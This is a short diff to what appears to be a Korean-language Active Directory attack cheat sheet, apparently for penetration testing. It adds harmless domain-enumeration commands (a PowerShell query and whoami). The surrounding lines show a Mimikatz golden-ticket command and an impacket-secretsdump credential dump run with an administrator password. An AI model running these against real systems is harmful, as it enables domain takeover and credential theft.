@@ -289,6 +289,10 @@ kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-XXXXXXXXXX
 ## 원격 실행 (Linux)
 
 ```bash
+# 도메인 이름 확인 둘중 하나 선택 가능
+Get-CimInstance Win32_ComputerSystem | Select-Object Name,Domain,PartOfDomain
+whoami
+
 # impacket-secretsdump (자격증명 있을 때)
 impacket-secretsdump corp.local/Administrator:'Password1!'@<IP>
 
